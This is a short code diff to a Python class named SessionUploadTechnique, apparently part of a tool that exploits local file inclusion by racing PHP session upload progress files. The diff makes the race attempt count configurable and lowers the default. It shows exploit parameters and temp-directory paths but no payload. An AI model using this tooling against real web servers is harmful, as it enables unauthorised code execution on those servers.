@@ -42,7 +42,7 @@ class SessionUploadTechnique(BaseTechnique):
         'C:/xampp/tmp',
     ]
 
-    MAX_ATTEMPTS = 1000
+    MAX_ATTEMPTS = 400
     LFI_THREADS = 15
     UPLOAD_SIZE = 200000
     CHUNK_SIZE = 512
@@ -185,11 +185,13 @@ class SessionUploadTechnique(BaseTechnique):
             f"\r\n"
         )
 
-        for attempt in range(1, self.MAX_ATTEMPTS + 1):
+        max_attempts = self.config.race_count
+
+        for attempt in range(1, max_attempts + 1):
             if attempt % 50 == 0:
                 self.logger.debug(
                     f"session race: "
-                    f"{attempt}/{self.MAX_ATTEMPTS} attempts...")
+                    f"{attempt}/{max_attempts} attempts...")
 
             result = self._session_race_attempt(
                 target, upload_headers.encode(),
@@ -208,7 +210,7 @@ class SessionUploadTechnique(BaseTechnique):
 
         self.logger.info(
             f"session upload progress: failed to win the race "
-            f"in {self.MAX_ATTEMPTS} attempts "
+            f"in {max_attempts} attempts "
             f"(save_path: {session_save_path})")
         return None
 
